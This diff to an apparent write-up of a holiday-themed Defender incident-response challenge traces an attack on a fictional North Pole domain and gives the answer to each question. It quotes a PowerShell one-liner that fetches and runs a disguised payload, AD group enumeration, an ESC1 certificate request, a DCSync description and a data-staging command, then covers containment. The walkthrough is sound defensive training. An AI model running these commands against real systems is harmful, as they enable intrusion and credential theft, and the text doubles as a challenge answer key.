@@ -98,13 +98,51 @@ This gives us the following output:
 $ProgressPreference='SilentlyContinue';$h=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('ZnJvc3RsaW5rLWNkbi5wbGFuZXRmcm9zdC5pY3U='));curl "https://$h/cdn/v2/blob" -OutFile $env:public/blob;sleep 10;move $env:public/blob $env:public/WebView2Host.exe;start $env:public/WebView2Host.exe;$a = "\45.94.31.176\a"                 # I am not a robot - Verification ID: a1b2c3
 ```
 
-We can see that this output contains yet another Base-64 string: `ZnJvc3RsaW5rLWNkbi5wbGFuZXRmcm9zdC5pY3U=` which when converted using the same recipe gives us: `frostlink-cdn.planetfrost.icu`.
+We can see that this output contains yet another Base-64 string: `ZnJvc3RsaW5rLWNkbi5wbGFuZXRmcm9zdC5pY3U=` which when converted using the same recipe gives us: **frostlink-cdn.planetfrost.icu**.
 
 
 ### Casing the kingdom ###
 >Inside now, the attacker went looking for a way up. From the foothold they quietly enumerated accounts, users, and group memberships until Defender for Identity flagged the reconnaissance. Which privileged group did they enumerate to find a target worth becoming?
 
+We can now look at the next alert in our timeline; "Sensitive credential memory was read" and looking closely at the process tree we can see that the attacker used the malicious app they installed to call `net group "Domain Admins" /domain` - this enumerates the privileged **Domain Admins** group in active directory.
 
+### Marked for impersonation ###
+>The attacker studied the domain and quietly chose one identity worth becoming. Which privileged account did they set their sights on?
+
+Further down in the process view for the same alert we can see the following command line: `certreq.exe -submit -config "np-ca-01.corp.northpole.com\NorthPole-CA" -attrib "SAN:upn=adm-evergreen@corp.northpole.com" C:\Users\Public\req.inf`.  This shows us that the attacker used the Windows Certificate Request utility (`certreq.exe`) to submit a certificate request to an Active Directory Certificate Services (AD CS) Certificate Authority (CA) whilst specifying the Subject Alternative Name (SAN) of the admin account **adm-evergreen**.  This triggered the next alert in our timeline: "Suspicious certificate request (ESC1).
+
+### The skeleton key ###
+>With a stolen identity in hand, the attacker reached for the one secret that unlocks the entire domain. Which account did they replicate?
+
+We can now skip the next alert in the timeline and look at: "Suspected DCSync attack (replication of directory services)".  In the alert story we see a handy summary saying: _adm-evergreen requested Active Directory replication (DRSUAPI GetNCChanges) from np-dc-01.corp.northpole.com from a non-domain-controller host (np-wks-pz.corp.northpole.com), retrieving secrets for krbtgt and other principals — a DCSync attack._ So the account they replicated is **krbtgt**.
+
+
+### A way back in ###
+>Careful attackers never rely on a single door. What did this one leave behind to return later?
+
+Now we should take a look at the alert witht the title "Suspicious additions to sensitive groups".  We can see that the attacker added a new user account to the Domain Admins group for persistence.  The user account in question is **svc-telemetry**.
+
+### The sensitive files ###
+>This was never about the workstations. The attacker came for the North Pole's most guarded work. Where did they take it from?
+
+The next alert in the incident's timeline is "Sensitive data staged for exfiltration in an archive".  We can see that the attacker ran the following command to collect and compress the data they intended to exfiltrate: `powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "Get-ChildItem \\np-research-01\Pyramid$ -Recurse -Include *.xlsx,*.ipynb,*.csv,*.docx | Compress-Archive -DestinationPath C:\Windows\Temp\np_research_archive.zip"`.  So the location they got the data from is **np-research-01**.
+
+### Cut the connection ###
+>The attacker's channel is still wide open. Shut it: block the external address they are using.
+>Block the indicated entity in the incident graph (Actions > Add Indicator > Block) to earn this objective.
+
+Going back to the Incident Graph view of incident ID102, we can simply click on the malicious IP address we identified earlier: `185.143.223.47`, then select Actions > Add Indicator.  Make sure that 'Block' is selected as a 'Response Action' and click Save.
+
+### Contain the first device ###
+>Cut the attacker off from where it all began: isolate np-wks-pz.
+>Approve the matching action in the Action Center to earn this objective.
+
+For this one we need to go to the 'Assets' screen and search for `np-wks-pz`, click on the workstation name, then click on the three-dot menu button at the top right and select **Isolate Device**.
+
+### Stop the leak ###
+>Data is still walking out the door: isolate np-research-01.
+>Approve the matching action in the Action Center to earn this objective.
+>Response actions can be taken from the Action Center or from the incident graph: isolate the device from either.
 
 
  #
